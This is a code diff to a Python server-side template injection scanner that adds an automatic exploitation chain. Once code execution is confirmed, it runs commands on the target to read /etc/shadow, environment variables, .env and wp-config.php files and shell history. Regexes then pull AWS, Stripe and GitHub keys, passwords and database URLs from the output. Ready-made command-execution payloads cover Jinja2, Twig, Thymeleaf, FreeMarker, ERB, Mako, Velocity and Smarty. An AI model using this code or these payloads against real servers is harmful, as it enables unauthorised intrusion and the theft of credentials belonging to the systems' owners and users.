@@ -272,6 +272,26 @@ class SSTIScanner:
                         f"[SSTI] VULNERABLE: {pname} engine={result.engine} "
                         f"rce={result.rce_possible} on {url[:50]}"
                     )
+
+                    # v7.4: Auto-exploit chain on confirmed RCE
+                    if result.rce_possible and result.engine:
+                        try:
+                            harvested = await self._auto_exploit_chain(
+                                url, pname, params, session,
+                                result.engine, waf_name,
+                            )
+                            if harvested:
+                                secrets = self._extract_secrets_from_output(harvested)
+                                result.rce_output = (
+                                    f"Auto-exploit: {len(harvested)} commands executed. "
+                                    f"Secrets found: {len(secrets)}\n"
+                                    + "\n".join(f"[{k}] {v[:200]}" for k, v in harvested.items())
+                                )[:2000]
+                                if secrets:
+                                    result.evidence += f" | Secrets: {secrets[:5]}"
+                        except Exception as e:
+                            logger.debug(f"[SSTI] Auto-exploit error: {e}")
+
             except Exception as e:
                 logger.debug(f"[SSTI] Error testing {pname}: {e}")
 
@@ -625,6 +645,177 @@ class SSTIScanner:
                     continue
 
         return results
+
+    # ──────────────────────────────────────────────────────────
+    # v7.4: Auto-Exploitation Chain
+    # ──────────────────────────────────────────────────────────
+
+    # Commands to execute when RCE is confirmed
+    _AUTO_EXPLOIT_CMDS = [
+        ("id", r'uid=\d+'),
+        ("whoami", r'\w+'),
+        ("cat /etc/passwd", r'root:'),
+        ("cat /etc/shadow", r'root:'),
+        ("env", r'[A-Z_]+='),
+        ("cat /proc/self/environ", r'[A-Z_]+='),
+        ("cat ~/.bash_history", r'.'),
+        ("cat /var/www/.env", r'[A-Z_]+='),
+        ("cat /app/.env", r'[A-Z_]+='),
+        ("cat /var/www/html/wp-config.php", r'DB_'),
+        ("cat /etc/hostname", r'.'),
+        ("uname -a", r'Linux|Darwin'),
+        ("ifconfig 2>/dev/null || ip addr", r'inet\b'),
+    ]
+
+    # Secret extraction regexes for RCE output
+    _SECRET_RX = [
+        re.compile(r'(?:password|passwd|pwd|secret|api.?key|token|auth)\s*[=:]\s*[\"\']?(\S+)', re.I),
+        re.compile(r'(AKIA[0-9A-Z]{16})', re.I),            # AWS access key
+        re.compile(r'(?:sk_live|sk_test)_[0-9a-zA-Z]{24,}'), # Stripe
+        re.compile(r'ghp_[0-9a-zA-Z]{36}'),                   # GitHub PAT
+        re.compile(r'(?:mysql|postgres|mongodb)://[^\s]+'),    # DB connection strings
+    ]
+
+    # Jinja2 sandbox escapes for Python 3.10+ (lipsum/cycler/joiner/namespace)
+    _JINJA2_SANDBOX_ESCAPES = [
+        # lipsum globals trick
+        "{{lipsum.__globals__['os'].popen('%s').read()}}",
+        # cycler globals
+        "{{cycler.__init__.__globals__.os.popen('%s').read()}}",
+        # joiner globals
+        "{{joiner.__init__.__globals__.os.popen('%s').read()}}",
+        # namespace globals
+        "{{namespace.__init__.__globals__.os.popen('%s').read()}}",
+        # config + import
+        "{{config.__class__.__init__.__globals__['os'].popen('%s').read()}}",
+        # MRO walk — find Popen subclass
+        "{%%for c in ''.__class__.__mro__[1].__subclasses__()%%}{%%if 'Popen' in c.__name__%%}{{c(['%s'],stdout=-1).communicate()[0].decode()}}{%%endif%%}{%%endfor%%}}",
+    ]
+
+    # Thymeleaf / SpringEL exploitation
+    _THYMELEAF_EXPLOIT = [
+        "${T(java.lang.Runtime).getRuntime().exec('%s')}",
+        "__${T(java.lang.Runtime).getRuntime().exec(new String[]{\"/bin/sh\",\"-c\",\"%s\"})}__::.x",
+        "${#rt = @java.lang.Runtime@getRuntime(), #rt.exec('%s')}",
+    ]
+
+    # Twig 3.x specific
+    _TWIG3_EXPLOIT = [
+        "{{['%s']|filter('system')}}",
+        "{{['%s']|map('exec')}}",
+        "{{['%s']|reduce('system')}}",
+    ]
+
+    async def _auto_exploit_chain(
+        self, url: str, param: str, params: Dict,
+        session: aiohttp.ClientSession,
+        engine: str, waf_name: Optional[str] = None,
+    ) -> Dict[str, str]:
+        """Execute auto-exploit chain: run commands, harvest secrets.
+
+        Returns dict of {command: output} for all successful extractions.
+        """
+        harvested: Dict[str, str] = {}
+
+        # Choose payload templates based on engine
+        templates = self._get_rce_templates(engine)
+        if not templates:
+            return harvested
+
+        # Find a working template first with 'id'
+        working_template = None
+        for tmpl in templates:
+            try:
+                payload = tmpl % "id"
+            except (TypeError, ValueError):
+                payload = tmpl.replace("%s", "id")
+
+            try:
+                test_url = self._inject_param(url, param, params, payload)
+                async with session.get(test_url, ssl=False,
+                                      timeout=aiohttp.ClientTimeout(total=self.timeout)) as resp:
+                    body = await resp.text(errors='replace')
+                if re.search(r'uid=\d+', body):
+                    working_template = tmpl
+                    harvested["id"] = body.strip()[:500]
+                    break
+            except Exception:
+                continue
+
+        if not working_template:
+            return harvested
+
+        # Execute auto-exploit commands using the working template
+        for cmd, indicator in self._AUTO_EXPLOIT_CMDS:
+            if cmd == "id" and "id" in harvested:
+                continue  # Already got it
+            try:
+                payload = working_template % cmd
+            except (TypeError, ValueError):
+                payload = working_template.replace("%s", cmd)
+
+            try:
+                test_url = self._inject_param(url, param, params, payload)
+                async with session.get(test_url, ssl=False,
+                                      timeout=aiohttp.ClientTimeout(total=self.timeout)) as resp:
+                    body = await resp.text(errors='replace')
+
+                if re.search(indicator, body):
+                    # Extract just the command output (heuristic: after payload echo)
+                    harvested[cmd] = body.strip()[:2000]
+            except Exception:
+                continue
+
+        if harvested:
+            logger.info(f"[SSTI] Auto-exploit chain: harvested {len(harvested)} outputs from {url[:50]}")
+
+        return harvested
+
+    def _get_rce_templates(self, engine: str) -> List[str]:
+        """Get RCE payload templates for command injection."""
+        templates = []
+        if engine == "jinja2":
+            templates = list(self._JINJA2_SANDBOX_ESCAPES)
+        elif engine == "twig":
+            templates = list(self._TWIG3_EXPLOIT)
+        elif engine == "thymeleaf":
+            templates = list(self._THYMELEAF_EXPLOIT)
+        elif engine == "freemarker":
+            templates = [
+                '<#assign ex="freemarker.template.utility.Execute"?new()>${ex("%s")}',
+                '${\"freemarker.template.utility.Execute\"?new()(\"%s\")}',
+            ]
+        elif engine == "erb":
+            templates = [
+                "<%= `%s` %>",
+                "<%= system('%s') %>",
+                "<%= IO.popen('%s').read() %>",
+            ]
+        elif engine == "mako":
+            templates = [
+                "${__import__('os').popen('%s').read()}",
+                "<%import os%>${os.popen('%s').read()}",
+            ]
+        elif engine == "velocity":
+            templates = [
+                "#set($x='')#set($rt=$x.class.forName('java.lang.Runtime'))#set($ex=$rt.getRuntime().exec('%s'))$ex",
+            ]
+        elif engine == "smarty":
+            templates = [
+                "{system('%s')}",
+            ]
+        return templates
+
+    def _extract_secrets_from_output(self, outputs: Dict[str, str]) -> List[str]:
+        """Extract secrets/credentials from command outputs."""
+        secrets = []
+        all_text = "\n".join(outputs.values())
+        for rx in self._SECRET_RX:
+            for match in rx.finditer(all_text):
+                secret = match.group(0)
+                if len(secret) > 3 and secret not in secrets:
+                    secrets.append(secret)
+        return secrets
 
     # ──────────────────────────────────────────────────────────
     # Utility
